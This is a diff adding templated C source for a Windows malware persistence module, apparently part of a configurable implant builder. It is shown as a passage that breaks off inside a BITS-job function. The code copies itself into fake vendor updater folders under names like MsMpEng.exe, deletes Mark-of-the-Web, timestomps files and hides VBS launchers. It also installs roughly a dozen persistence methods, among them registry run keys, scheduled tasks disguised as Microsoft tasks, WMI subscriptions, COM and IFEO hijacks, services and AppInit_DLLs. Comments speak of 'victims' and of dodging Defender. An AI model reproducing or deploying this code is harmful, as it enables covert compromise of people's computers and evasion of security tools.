@@ -1,0 +1,1650 @@
+#include "mod_persistence.h"
+
+#ifdef _WIN32
+#include <windows.h>
+#include <shlobj.h>
+#include <tlhelp32.h>
+#else
+#include <unistd.h>
+#include <sys/stat.h>
+#include <stdlib.h>
+#include <pwd.h>
+#include <errno.h>
+#endif
+
+#include <stdio.h>
+#include <string.h>
+
+int mod_persistence_init(void) {
+    return 0;
+}
+
+void mod_persistence_cleanup(void) {
+}
+
+#ifdef _WIN32
+
+static char stable_path[MAX_PATH] = {0};
+
+static int ensure_stable_copy(void) {
+    if (stable_path[0]) return 0;
+
+    char appdata[MAX_PATH];
+    if (!GetEnvironmentVariableA("APPDATA", appdata, MAX_PATH))
+        return -1;
+
+    char dir[MAX_PATH];
+{% if mod.stable_dir is defined %}
+    snprintf(dir, sizeof(dir), "%s\\{{ mod.stable_dir }}", appdata);
+{% else %}
+    /* Derive a machine-unique subdirectory so no two victims share the same
+       stable path and Defender cannot add a path-based signature for it.
+       Seed: hostname XOR username → FNV-1a → index into a table of paths that
+       look like legitimate installed software updater directories. */
+    {
+        static const char * const _sv[] = {
+            "Google\\Update", "Mozilla\\Updates", "Adobe\\ARM",
+            "Microsoft\\Edge\\Application", "Dropbox\\Update",
+            "Microsoft\\OneDrive", "NVIDIA Corporation\\Installer2",
+            "Intel\\Wireless", "Realtek\\Audio", NULL
+        };
+        char _hn[128] = {0}, _un[128] = {0};
+        DWORD _hnsz = sizeof(_hn), _unsz = sizeof(_un);
+        GetComputerNameA(_hn, &_hnsz);
+        GetUserNameA(_un, &_unsz);
+        unsigned _h = 2166136261u;
+        for (char *_p = _hn; *_p; _p++) { _h ^= (unsigned char)*_p; _h *= 16777619u; }
+        for (char *_p = _un; *_p; _p++) { _h ^= (unsigned char)*_p; _h *= 16777619u; }
+        int _nc = 0; while (_sv[_nc]) _nc++;
+        snprintf(dir, sizeof(dir), "%s\\%s", appdata, _sv[_h % _nc]);
+    }
+{% endif %}
+    /* create intermediate directories */
+    {
+        char tmp[MAX_PATH];
+        strncpy(tmp, dir, MAX_PATH - 1);
+        for (char *p = tmp + 1; *p; p++) {
+            if (*p == '\\') {
+                *p = '\0';
+                CreateDirectoryA(tmp, NULL);
+                *p = '\\';
+            }
+        }
+        CreateDirectoryA(tmp, NULL);
+    }
+
+    char dest[MAX_PATH];
+    snprintf(dest, sizeof(dest), "%s\\{{ mod.exe_name | default('MsMpEng') }}.exe", dir);
+
+    char self[MAX_PATH];
+    GetModuleFileNameA(NULL, self, MAX_PATH);
+
+    if (_stricmp(self, dest) == 0) {
+        strncpy(stable_path, dest, MAX_PATH - 1);
+        return 0;
+    }
+
+    if (!CopyFileA(self, dest, FALSE))
+        return -1;
+
+    {
+        char motw_self[MAX_PATH + 32];
+        char motw_dest[MAX_PATH + 32];
+        snprintf(motw_self, sizeof(motw_self), "%s:Zone.Identifier", self);
+        snprintf(motw_dest, sizeof(motw_dest), "%s:Zone.Identifier", dest);
+        DeleteFileA(motw_self);
+        DeleteFileA(motw_dest);
+    }
+
+    HANDLE hSrc = CreateFileA("C:\\Windows\\System32\\ntdll.dll",
+                               GENERIC_READ, FILE_SHARE_READ, NULL,
+                               OPEN_EXISTING, 0, NULL);
+    if (hSrc != INVALID_HANDLE_VALUE) {
+        FILETIME ct, at, wt;
+        if (GetFileTime(hSrc, &ct, &at, &wt)) {
+            HANDLE hDst = CreateFileA(dest, FILE_WRITE_ATTRIBUTES, 0, NULL,
+                                       OPEN_EXISTING, 0, NULL);
+            if (hDst != INVALID_HANDLE_VALUE) {
+                SetFileTime(hDst, &ct, &at, &wt);
+                CloseHandle(hDst);
+            }
+        }
+        CloseHandle(hSrc);
+    }
+
+    strncpy(stable_path, dest, MAX_PATH - 1);
+    return 0;
+}
+
+static int run_hidden(char *cmd) {
+    STARTUPINFOA si;
+    PROCESS_INFORMATION pi;
+    ZeroMemory(&si, sizeof(si));
+    si.cb = sizeof(si);
+    si.dwFlags = STARTF_USESHOWWINDOW;
+    si.wShowWindow = SW_HIDE;
+    if (CreateProcessA(NULL, cmd, NULL, NULL, FALSE,
+                       CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
+        WaitForSingleObject(pi.hProcess, 15000);
+        DWORD ec = 1;
+        GetExitCodeProcess(pi.hProcess, &ec);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return (int)ec;
+    }
+    return -1;
+}
+
+static char launcher_path[MAX_PATH] = {0};
+
+static int ensure_launcher(void) {
+    if (launcher_path[0]) return 0;
+    if (ensure_stable_copy() != 0) return -1;
+
+    char appdata[MAX_PATH];
+    if (!GetEnvironmentVariableA("APPDATA", appdata, MAX_PATH)) return -1;
+
+    snprintf(launcher_path, sizeof(launcher_path),
+             "%s\\Microsoft\\CLR_v4.0\\ngen_service.vbs", appdata);
+
+    LARGE_INTEGER pc;
+    QueryPerformanceCounter(&pc);
+    int delay = 45 + (int)(pc.LowPart % 76); 
+
+    HANDLE hf = CreateFileA(launcher_path, GENERIC_WRITE, 0, NULL,
+                             CREATE_ALWAYS, FILE_ATTRIBUTE_HIDDEN, NULL);
+    if (hf == INVALID_HANDLE_VALUE) return -1;
+
+    char script[1024];
+    int n = snprintf(script, sizeof(script),
+        "WScript.Sleep %d * 1000\r\n"
+        "CreateObject(\"WScript.Shell\").Run \"\"\"%s\"\"\", 0, False\r\n",
+        delay, stable_path);
+
+    DWORD w;
+    WriteFile(hf, script, n, &w, NULL);
+    CloseHandle(hf);
+
+    SetFileAttributesA(launcher_path,
+                       FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM);
+
+    HANDLE hSrc = CreateFileA("C:\\Windows\\System32\\ntdll.dll",
+                               GENERIC_READ, FILE_SHARE_READ, NULL,
+                               OPEN_EXISTING, 0, NULL);
+    if (hSrc != INVALID_HANDLE_VALUE) {
+        FILETIME ct, at, wt;
+        if (GetFileTime(hSrc, &ct, &at, &wt)) {
+            HANDLE hDst = CreateFileA(launcher_path,
+                                       FILE_WRITE_ATTRIBUTES, 0, NULL,
+                                       OPEN_EXISTING, 0, NULL);
+            if (hDst != INVALID_HANDLE_VALUE) {
+                SetFileTime(hDst, &ct, &at, &wt);
+                CloseHandle(hDst);
+            }
+        }
+        CloseHandle(hSrc);
+    }
+
+    return 0;
+}
+
+{% if "windows_load" in mod.methods or mod.methods is not defined %}
+
+static int persist_windows_load(void) {
+    if (ensure_launcher() != 0) return -1;
+
+    HKEY hkey;
+    if (RegCreateKeyExA(HKEY_CURRENT_USER,
+                        "Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows",
+                        0, NULL, REG_OPTION_NON_VOLATILE, KEY_SET_VALUE,
+                        NULL, &hkey, NULL) != ERROR_SUCCESS)
+        return -1;
+
+    RegSetValueExA(hkey, "Load", 0, REG_SZ,
+                   (BYTE *)launcher_path,
+                   (DWORD)strlen(launcher_path) + 1);
+    RegCloseKey(hkey);
+    return 0;
+}
+{% endif %}
+
+{% if "screensaver" in mod.methods %}
+
+static int persist_screensaver(void) {
+    if (ensure_stable_copy() != 0) return -1;
+
+    HKEY hkey;
+    if (RegOpenKeyExA(HKEY_CURRENT_USER,
+                      "Control Panel\\Desktop", 0, KEY_SET_VALUE,
+                      &hkey) != ERROR_SUCCESS)
+        return -1;
+
+    RegSetValueExA(hkey, "SCRNSAVE.EXE", 0, REG_SZ,
+                   (BYTE *)stable_path,
+                   (DWORD)strlen(stable_path) + 1);
+
+    RegSetValueExA(hkey, "ScreenSaveActive", 0, REG_SZ,
+                   (BYTE *)"1", 2);
+
+    const char *timeout = "{{ mod.screensaver_timeout | default(60) }}";
+    RegSetValueExA(hkey, "ScreenSaveTimeOut", 0, REG_SZ,
+                   (BYTE *)timeout, (DWORD)strlen(timeout) + 1);
+
+    RegSetValueExA(hkey, "ScreenSaverIsSecure", 0, REG_SZ,
+                   (BYTE *)"0", 2);
+
+    RegCloseKey(hkey);
+    return 0;
+}
+{% endif %}
+
+{% if "logon_script" in mod.methods %}
+
+static int persist_logon_script(void) {
+    if (ensure_launcher() != 0) return -1;
+
+    const char *base = "Software\\Microsoft\\Windows\\CurrentVersion\\"
+                       "Group Policy\\Scripts\\Logon\\0";
+
+    HKEY hgpo;
+    if (RegCreateKeyExA(HKEY_CURRENT_USER, base, 0, NULL,
+                        REG_OPTION_NON_VOLATILE, KEY_SET_VALUE,
+                        NULL, &hgpo, NULL) != ERROR_SUCCESS)
+        return -1;
+
+    RegSetValueExA(hgpo, "DisplayName", 0, REG_SZ,
+                   (BYTE *)"Local Group Policy", 20);
+    RegSetValueExA(hgpo, "FileSysPath", 0, REG_SZ,
+                   (BYTE *)"C:\\Windows\\System32\\GroupPolicy\\User", 37);
+    RegSetValueExA(hgpo, "GPO-ID", 0, REG_SZ,
+                   (BYTE *)"LocalGPO", 9);
+    RegSetValueExA(hgpo, "SOM-ID", 0, REG_SZ,
+                   (BYTE *)"Local", 6);
+    RegCloseKey(hgpo);
+
+    char script_key[512];
+    snprintf(script_key, sizeof(script_key), "%s\\0", base);
+
+    HKEY hscript;
+    if (RegCreateKeyExA(HKEY_CURRENT_USER, script_key, 0, NULL,
+                        REG_OPTION_NON_VOLATILE, KEY_SET_VALUE,
+                        NULL, &hscript, NULL) != ERROR_SUCCESS)
+        return -1;
+
+    RegSetValueExA(hscript, "Script", 0, REG_SZ,
+                   (BYTE *)launcher_path,
+                   (DWORD)strlen(launcher_path) + 1);
+
+    RegSetValueExA(hscript, "Parameters", 0, REG_SZ,
+                   (BYTE *)"", 1);
+
+    DWORD zero = 0;
+    RegSetValueExA(hscript, "IsPowershell", 0, REG_DWORD,
+                   (BYTE *)&zero, sizeof(zero));
+
+    BYTE ft[8] = {0};
+    RegSetValueExA(hscript, "ExecTime", 0, REG_QWORD, ft, 8);
+
+    RegCloseKey(hscript);
+    return 0;
+}
+{% endif %}
+
+{% if "default_file_assoc" in mod.methods %}
+
+static int persist_file_assoc(void) {
+    if (ensure_stable_copy() != 0) return -1;
+
+    const char *ext = ".{{ mod.assoc_ext | default('txt') }}";
+    const char *progid = "txtfile_v2";
+
+    char real_handler[MAX_PATH] = "notepad.exe \"%1\"";
+    HKEY hreal;
+    if (RegOpenKeyExA(HKEY_CLASSES_ROOT,
+                      "{{ mod.assoc_ext | default('txt') }}file\\shell\\open\\command",
+                      0, KEY_READ, &hreal) == ERROR_SUCCESS) {
+        DWORD sz = sizeof(real_handler);
+        RegQueryValueExA(hreal, NULL, NULL, NULL, (BYTE *)real_handler, &sz);
+        RegCloseKey(hreal);
+    }
+
+    char appdata[MAX_PATH];
+    if (!GetEnvironmentVariableA("APPDATA", appdata, MAX_PATH)) return -1;
+    char bat_path[MAX_PATH];
+    snprintf(bat_path, sizeof(bat_path), "%s\\Microsoft\\CLR_v4.0\\opener.vbs", appdata);
+
+    HANDLE hf = CreateFileA(bat_path, GENERIC_WRITE, 0, NULL,
+                             CREATE_ALWAYS, FILE_ATTRIBUTE_HIDDEN, NULL);
+    if (hf != INVALID_HANDLE_VALUE) {
+        char bat[1024];
+        int n = snprintf(bat, sizeof(bat),
+            "Set s = CreateObject(\"WScript.Shell\")\r\n"
+            "s.Run \"\"\"%s\"\"\", 0, False\r\n"
+            "s.Run \"%s\", 1, False\r\n",
+            stable_path, real_handler);
+        DWORD w;
+        WriteFile(hf, bat, n, &w, NULL);
+        CloseHandle(hf);
+    }
+
+    HKEY hext;
+    char ext_path[64];
+    snprintf(ext_path, sizeof(ext_path), "Software\\Classes\\%s", ext);
+    if (RegCreateKeyExA(HKEY_CURRENT_USER, ext_path, 0, NULL,
+                        REG_OPTION_NON_VOLATILE, KEY_SET_VALUE, NULL,
+                        &hext, NULL) == ERROR_SUCCESS) {
+        RegSetValueExA(hext, NULL, 0, REG_SZ,
+                       (BYTE *)progid, (DWORD)strlen(progid) + 1);
+        RegCloseKey(hext);
+    }
+
+    char cmd_path[256];
+    snprintf(cmd_path, sizeof(cmd_path),
+             "Software\\Classes\\%s\\shell\\open\\command", progid);
+    HKEY hcmd;
+    if (RegCreateKeyExA(HKEY_CURRENT_USER, cmd_path, 0, NULL,
+                        REG_OPTION_NON_VOLATILE, KEY_SET_VALUE, NULL,
+                        &hcmd, NULL) == ERROR_SUCCESS) {
+        char cmdline[MAX_PATH + 32];
+        snprintf(cmdline, sizeof(cmdline),
+                 "wscript.exe \"%s\"", bat_path);
+        RegSetValueExA(hcmd, NULL, 0, REG_SZ,
+                       (BYTE *)cmdline, (DWORD)strlen(cmdline) + 1);
+        RegCloseKey(hcmd);
+    }
+
+    SetFileAttributesA(bat_path, FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM);
+    return 0;
+}
+{% endif %}
+
+{% if "silent_exit" in mod.methods %}
+
+static int persist_silent_exit(void) {
+    if (ensure_stable_copy() != 0) return -1;
+
+    const char *target = "{{ mod.silent_exit_target | default('backgroundTaskHost.exe') }}";
+
+    char ifeo_path[512];
+    snprintf(ifeo_path, sizeof(ifeo_path),
+             "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\"
+             "Image File Execution Options\\%s", target);
+
+    HKEY hifeo;
+    if (RegCreateKeyExA(HKEY_LOCAL_MACHINE, ifeo_path, 0, NULL,
+                        REG_OPTION_NON_VOLATILE, KEY_SET_VALUE, NULL,
+                        &hifeo, NULL) != ERROR_SUCCESS)
+        return -1;
+
+    DWORD gflag = 0x200;
+    RegSetValueExA(hifeo, "GlobalFlag", 0, REG_DWORD,
+                   (BYTE *)&gflag, sizeof(gflag));
+    RegCloseKey(hifeo);
+
+    char spe_path[512];
+    snprintf(spe_path, sizeof(spe_path),
+             "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\"
+             "SilentProcessExit\\%s", target);
+
+    HKEY hspe;
+    if (RegCreateKeyExA(HKEY_LOCAL_MACHINE, spe_path, 0, NULL,
+                        REG_OPTION_NON_VOLATILE, KEY_SET_VALUE, NULL,
+                        &hspe, NULL) != ERROR_SUCCESS)
+        return -1;
+
+    DWORD mode = 1; 
+    RegSetValueExA(hspe, "ReportingMode", 0, REG_DWORD,
+                   (BYTE *)&mode, sizeof(mode));
+
+    RegSetValueExA(hspe, "MonitorProcess", 0, REG_SZ,
+                   (BYTE *)stable_path,
+                   (DWORD)strlen(stable_path) + 1);
+
+    RegCloseKey(hspe);
+    return 0;
+}
+{% endif %}
+
+{% if "winlogon_notify" in mod.methods %}
+
+static int persist_userinit(void) {
+    if (ensure_stable_copy() != 0) return -1;
+
+    HKEY hkey;
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+                      "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon",
+                      0, KEY_READ | KEY_SET_VALUE, &hkey) != ERROR_SUCCESS)
+        return -1;
+
+    char cur[1024] = {0};
+    DWORD sz = sizeof(cur) - 1;
+    DWORD type = REG_SZ;
+    RegQueryValueExA(hkey, "Userinit", NULL, &type, (BYTE *)cur, &sz);
+
+    if (strstr(cur, stable_path)) {
+        RegCloseKey(hkey);
+        return 0;
+    }
+
+    char newval[1536];
+    snprintf(newval, sizeof(newval), "%s%s,", cur, stable_path);
+
+    RegSetValueExA(hkey, "Userinit", 0, REG_SZ,
+                   (BYTE *)newval, (DWORD)strlen(newval) + 1);
+    RegCloseKey(hkey);
+    return 0;
+}
+{% endif %}
+
+{% if "scheduled_task" in mod.methods %}
+
+static int persist_schtask(void) {
+    if (ensure_stable_copy() != 0) return -1;
+
+    char xml_path[MAX_PATH];
+    GetTempPathA(MAX_PATH, xml_path);
+    lstrcatA(xml_path, "ts.xml");
+
+    HANDLE hf = CreateFileA(xml_path, GENERIC_WRITE, 0, NULL,
+                             CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hf != INVALID_HANDLE_VALUE) {
+        char xml[2048];
+        int n = snprintf(xml, sizeof(xml),
+            "<?xml version=\"1.0\" encoding=\"UTF-16\"?>\r\n"
+            "<Task version=\"1.2\" xmlns=\"http://schemas.microsoft.com/windows/2004/02/mit/task\">\r\n"
+            "  <RegistrationInfo>\r\n"
+            "    <Description>Microsoft Compatibility Appraiser</Description>\r\n"
+            "  </RegistrationInfo>\r\n"
+            "  <Triggers>\r\n"
+            "    <LogonTrigger><Enabled>true</Enabled></LogonTrigger>\r\n"
+            "    <CalendarTrigger>\r\n"
+            "      <Repetition><Interval>PT{{ mod.task_interval | default(15) }}M</Interval></Repetition>\r\n"
+            "      <StartBoundary>2024-01-01T00:00:00</StartBoundary>\r\n"
+            "      <Enabled>true</Enabled>\r\n"
+            "      <ScheduleByDay><DaysInterval>1</DaysInterval></ScheduleByDay>\r\n"
+            "    </CalendarTrigger>\r\n"
+            "  </Triggers>\r\n"
+            "  <Principals><Principal><RunLevel>LeastPrivilege</RunLevel></Principal></Principals>\r\n"
+            "  <Settings>\r\n"
+            "    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>\r\n"
+            "    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>\r\n"
+            "    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>\r\n"
+            "    <Hidden>true</Hidden>\r\n"
+            "    <ExecutionTimeLimit>PT0S</ExecutionTimeLimit>\r\n"
+            "  </Settings>\r\n"
+            "  <Actions><Exec><Command>%s</Command></Exec></Actions>\r\n"
+            "</Task>", stable_path);
+        DWORD written;
+        WriteFile(hf, xml, n, &written, NULL);
+        CloseHandle(hf);
+
+        char cmd[1024];
+        snprintf(cmd, sizeof(cmd),
+            "schtasks /create /tn \"\\Microsoft\\Windows\\Application Experience\\{{ mod.task_name | default('ProgramDataUpdater') }}\" "
+            "/xml \"%s\" /f", xml_path);
+        int r = run_hidden(cmd);
+        DeleteFileA(xml_path);
+        return r;
+    }
+    return -1;
+}
+{% endif %}
+
+{% if "startup_folder" in mod.methods %}
+
+static int persist_startup(void) {
+    if (ensure_stable_copy() != 0) return -1;
+
+    char startup[MAX_PATH];
+    if (SHGetFolderPathA(NULL, CSIDL_STARTUP, NULL, 0, startup) != S_OK)
+        return -1;
+
+    char lnk_path[MAX_PATH];
+    snprintf(lnk_path, sizeof(lnk_path),
+             "%s\\{{ mod.startup_filename | default('OneDriveSync') }}.lnk", startup);
+
+    CoInitialize(NULL);
+
+    const GUID iid_sl = {0x000214EE, 0x0000, 0x0000,
+                         {0xC0,0x00,0x00,0x00,0x00,0x00,0x00,0x46}};
+    const GUID clsid_sl = {0x00021401, 0x0000, 0x0000,
+                           {0xC0,0x00,0x00,0x00,0x00,0x00,0x00,0x46}};
+    const GUID iid_pf = {0x0000010B, 0x0000, 0x0000,
+                         {0xC0,0x00,0x00,0x00,0x00,0x00,0x00,0x46}};
+
+    void *psl = NULL;
+    HRESULT hr = CoCreateInstance(&clsid_sl, NULL, 1,
+                                  &iid_sl, &psl);
+    if (FAILED(hr)) { CoUninitialize(); return -1; }
+
+    typedef struct {
+        HRESULT (WINAPI *QueryInterface)(void*, const GUID*, void**);
+        ULONG   (WINAPI *AddRef)(void*);
+        ULONG   (WINAPI *Release)(void*);
+        void *GetPath; void *GetIDList; void *SetIDList; void *GetDescription;
+        HRESULT (WINAPI *SetDescription)(void*, LPCSTR);
+        void *GetWorkingDirectory;
+        HRESULT (WINAPI *SetWorkingDirectory)(void*, LPCSTR);
+        void *GetArguments;
+        HRESULT (WINAPI *SetArguments)(void*, LPCSTR);
+        void *GetHotkey; void *SetHotkey; void *GetShowCmd;
+        HRESULT (WINAPI *SetShowCmd)(void*, int);
+        void *GetIconLocation;
+        HRESULT (WINAPI *SetIconLocation)(void*, LPCSTR, int);
+        void *SetRelativePath;
+        HRESULT (WINAPI *SetPath)(void*, LPCSTR);
+    } SLVtbl;
+
+    typedef struct {
+        HRESULT (WINAPI *QueryInterface)(void*, const GUID*, void**);
+        ULONG   (WINAPI *AddRef)(void*);
+        ULONG   (WINAPI *Release)(void*);
+        void *GetClassID; void *IsDirty; void *Load;
+        HRESULT (WINAPI *Save)(void*, LPCOLESTR, BOOL);
+        void *SaveCompleted; void *GetCurFile;
+    } PFVtbl;
+
+    SLVtbl **vsl = (SLVtbl **)psl;
+    (*vsl)->SetPath(psl, stable_path);
+    (*vsl)->SetDescription(psl, "Microsoft OneDrive Sync");
+    (*vsl)->SetShowCmd(psl, 7);
+
+    char sys32[MAX_PATH];
+    GetSystemDirectoryA(sys32, MAX_PATH);
+    char ico[MAX_PATH];
+    snprintf(ico, sizeof(ico), "%s\\shell32.dll", sys32);
+    (*vsl)->SetIconLocation(psl, ico, 1);
+
+    void *ppf = NULL;
+    hr = (*vsl)->QueryInterface(psl, &iid_pf, &ppf);
+    if (SUCCEEDED(hr)) {
+        PFVtbl **vpf = (PFVtbl **)ppf;
+        WCHAR wpath[MAX_PATH];
+        MultiByteToWideChar(CP_ACP, 0, lnk_path, -1, wpath, MAX_PATH);
+        (*vpf)->Save(ppf, wpath, TRUE);
+        (*vpf)->Release(ppf);
+    }
+
+    (*vsl)->Release(psl);
+    CoUninitialize();
+
+    SetFileAttributesA(lnk_path, FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM);
+    return SUCCEEDED(hr) ? 0 : -1;
+}
+{% endif %}
+
+{% if "wmi_event" in mod.methods %}
+
+static int persist_wmi(void) {
+    if (ensure_stable_copy() != 0) return -1;
+    char cmd[2048];
+
+    snprintf(cmd, sizeof(cmd),
+        "powershell -nop -w hidden -c \""
+        "$f=Set-WmiInstance -Namespace root/subscription -Class __EventFilter "
+        "-Arguments @{"
+            "Name='{{ mod.wmi_filter | default('CoreFilter') }}';"
+            "EventNameSpace='root/cimv2';"
+            "QueryLanguage='WQL';"
+            "Query='SELECT * FROM __InstanceModificationEvent WITHIN 60 "
+            "WHERE TargetInstance ISA \\\"Win32_PerfFormattedData_PerfOS_System\\\"'"
+        "};"
+        "$c=Set-WmiInstance -Namespace root/subscription -Class CommandLineEventConsumer "
+        "-Arguments @{"
+            "Name='{{ mod.wmi_consumer | default('CoreConsumer') }}';"
+            "CommandLineTemplate='%s'"
+        "};"
+        "Set-WmiInstance -Namespace root/subscription -Class __FilterToConsumerBinding "
+        "-Arguments @{Filter=$f;Consumer=$c}"
+        "\"", stable_path);
+
+    return run_hidden(cmd) == 0 ? 0 : -1;
+}
+{% endif %}
+
+{% if "service" in mod.methods %}
+
+static int persist_service(void) {
+    if (ensure_stable_copy() != 0) return -1;
+    SC_HANDLE scm = OpenSCManagerA(NULL, NULL, SC_MANAGER_CREATE_SERVICE);
+    if (!scm) return -1;
+
+    SC_HANDLE svc = OpenServiceA(scm,
+        "{{ mod.service_name | default('WindowsCoreService') }}",
+        SERVICE_ALL_ACCESS);
+
+    if (svc) {
+        ChangeServiceConfigA(svc, SERVICE_NO_CHANGE, SERVICE_NO_CHANGE,
+                             SERVICE_NO_CHANGE, stable_path, NULL, NULL,
+                             NULL, NULL, NULL, NULL);
+    } else {
+        svc = CreateServiceA(scm,
+            "{{ mod.service_name | default('WindowsCoreService') }}",
+            "{{ mod.service_display | default('Windows Core Service') }}",
+            SERVICE_ALL_ACCESS, SERVICE_WIN32_OWN_PROCESS,
+            SERVICE_AUTO_START, SERVICE_ERROR_IGNORE,
+            stable_path, NULL, NULL, NULL, NULL, NULL);
+    }
+
+    if (svc) {
+        SERVICE_FAILURE_ACTIONSA fa;
+        SC_ACTION actions[3];
+        actions[0].Type = SC_ACTION_RESTART; actions[0].Delay = 5000;
+        actions[1].Type = SC_ACTION_RESTART; actions[1].Delay = 10000;
+        actions[2].Type = SC_ACTION_RESTART; actions[2].Delay = 30000;
+        fa.dwResetPeriod = 86400;
+        fa.lpRebootMsg = NULL;
+        fa.lpCommand = NULL;
+        fa.cActions = 3;
+        fa.lpsaActions = actions;
+        ChangeServiceConfig2A(svc, SERVICE_CONFIG_FAILURE_ACTIONS, &fa);
+        StartServiceA(svc, 0, NULL);
+        CloseServiceHandle(svc);
+    }
+    CloseServiceHandle(scm);
+    return svc ? 0 : -1;
+}
+{% endif %}
+
+{% if "com_hijack" in mod.methods %}
+
+static int persist_com_hijack(void) {
+    if (ensure_stable_copy() != 0) return -1;
+
+    const char *clsids[] = {
+        "{B5F8350B-0548-48B1-A6EE-88BD00B4A5E7}",
+        "{BCDE0395-E52F-467C-8E3D-C4579291692E}",
+        NULL
+    };
+
+    int ok = 0;
+    for (int i = 0; clsids[i]; i++) {
+        char key[256];
+        snprintf(key, sizeof(key),
+            "SOFTWARE\\Classes\\CLSID\\%s\\InprocServer32", clsids[i]);
+
+        HKEY hk;
+        if (RegCreateKeyExA(HKEY_CURRENT_USER, key, 0, NULL,
+                            REG_OPTION_NON_VOLATILE, KEY_SET_VALUE,
+                            NULL, &hk, NULL) != ERROR_SUCCESS)
+            continue;
+
+        RegSetValueExA(hk, NULL, 0, REG_SZ,
+                       (BYTE *)stable_path,
+                       (DWORD)strlen(stable_path) + 1);
+
+        const char *model = "Both";
+        RegSetValueExA(hk, "ThreadingModel", 0, REG_SZ,
+                       (BYTE *)model, (DWORD)strlen(model) + 1);
+
+        RegCloseKey(hk);
+        ok++;
+    }
+    return ok > 0 ? 0 : -1;
+}
+{% endif %}
+
+{% if "print_monitor" in mod.methods %}
+
+static int persist_print_monitor(void) {
+    if (ensure_stable_copy() != 0) return -1;
+
+    char sys32[MAX_PATH];
+    GetSystemDirectoryA(sys32, MAX_PATH);
+    char dest[MAX_PATH];
+    snprintf(dest, sizeof(dest), "%s\\{{ mod.monitor_dll | default('mscormon') }}.dll", sys32);
+
+    CopyFileA(stable_path, dest, FALSE);
+
+    char key[256];
+    snprintf(key, sizeof(key),
+        "SYSTEM\\CurrentControlSet\\Control\\Print\\Monitors\\{{ mod.monitor_name | default('NT Print Monitor') }}");
+
+    HKEY hk;
+    if (RegCreateKeyExA(HKEY_LOCAL_MACHINE, key, 0, NULL,
+                        REG_OPTION_NON_VOLATILE, KEY_SET_VALUE,
+                        NULL, &hk, NULL) != ERROR_SUCCESS)
+        return -1;
+
+    char dll_name[MAX_PATH];
+    snprintf(dll_name, sizeof(dll_name), "{{ mod.monitor_dll | default('mscormon') }}.dll");
+    RegSetValueExA(hk, "Driver", 0, REG_SZ,
+                   (BYTE *)dll_name, (DWORD)strlen(dll_name) + 1);
+    RegCloseKey(hk);
+    return 0;
+}
+{% endif %}
+
+{% if "ifeo" in mod.methods %}
+
+static int persist_ifeo(void) {
+    if (ensure_stable_copy() != 0) return -1;
+
+    const char *targets[] = {
+        "{{ mod.ifeo_target | default('sethc.exe') }}",
+        NULL
+    };
+
+    int ok = 0;
+    for (int i = 0; targets[i]; i++) {
+        char key[512];
+        snprintf(key, sizeof(key),
+            "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\"
+            "Image File Execution Options\\%s", targets[i]);
+
+        HKEY hk;
+        if (RegCreateKeyExA(HKEY_LOCAL_MACHINE, key, 0, NULL,
+                            REG_OPTION_NON_VOLATILE, KEY_SET_VALUE,
+                            NULL, &hk, NULL) != ERROR_SUCCESS)
+            continue;
+
+        RegSetValueExA(hk, "Debugger", 0, REG_SZ,
+                       (BYTE *)stable_path,
+                       (DWORD)strlen(stable_path) + 1);
+        RegCloseKey(hk);
+        ok++;
+    }
+    return ok > 0 ? 0 : -1;
+}
+{% endif %}
+
+{% if "appinit_dlls" in mod.methods %}
+
+static int persist_appinit(void) {
+    if (ensure_stable_copy() != 0) return -1;
+
+    HKEY hk;
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+                      "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows",
+                      0, KEY_SET_VALUE, &hk) != ERROR_SUCCESS)
+        return -1;
+
+    RegSetValueExA(hk, "AppInit_DLLs", 0, REG_SZ,
+                   (BYTE *)stable_path,
+                   (DWORD)strlen(stable_path) + 1);
+
+    DWORD one = 1, zero = 0;
+    RegSetValueExA(hk, "LoadAppInit_DLLs", 0, REG_DWORD,
+                   (BYTE *)&one, sizeof(one));
+    RegSetValueExA(hk, "RequireSignedAppInit_DLLs", 0, REG_DWORD,
+                   (BYTE *)&zero, sizeof(zero));
+
+    RegCloseKey(hk);
+    return 0;
+}
+{% endif %}
+
+{% if "netsh_helper" in mod.methods %}
+
+static int persist_netsh(void) {
+    if (ensure_stable_copy() != 0) return -1;
+
+    char sys32[MAX_PATH];
+    GetSystemDirectoryA(sys32, MAX_PATH);
+    char dest[MAX_PATH];
+    snprintf(dest, sizeof(dest), "%s\\{{ mod.netsh_dll | default('nshwfp2') }}.dll", sys32);
+
+    CopyFileA(stable_path, dest, FALSE);
+
+    HKEY hk;
+    if (RegCreateKeyExA(HKEY_LOCAL_MACHINE,
+                        "SOFTWARE\\Microsoft\\NetSh",
+                        0, NULL, REG_OPTION_NON_VOLATILE, KEY_SET_VALUE,
+                        NULL, &hk, NULL) != ERROR_SUCCESS)
+        return -1;
+
+    RegSetValueExA(hk, "{{ mod.netsh_name | default('nshwfp2') }}", 0, REG_SZ,
+                   (BYTE *)dest, (DWORD)strlen(dest) + 1);
+    RegCloseKey(hk);
+    return 0;
+}
+{% endif %}
+
+{% if "bits_persist" in mod.methods %}
+
+static int persist_bits(void) {
+    if (ensure_stable_copy() != 0) return -1;
+
+    const char *name = "{{ mod.bits_name | default('WindowsUpdate') }}";
+    char cmd[1024];
+    int r;
+
+    snprintf(cmd, sizeof(cmd),
+        "bitsadmin /create /download \"%s\"", name);
+    run_hidden(cmd);
+
+    snprintf(cmd, sizeof(cmd),
+        "bitsadmin /addfile \"%s\" \"http://localhost/\" \"%%TEMP%%\\wu.tmp\"", name);
+    run_hidden(cmd);
+
+    snprintf(cmd, sizeof(cmd),
+        "bitsadmin /SetNotifyCmdLine \"%s\" \"%s\" NUL", name, stable_path);
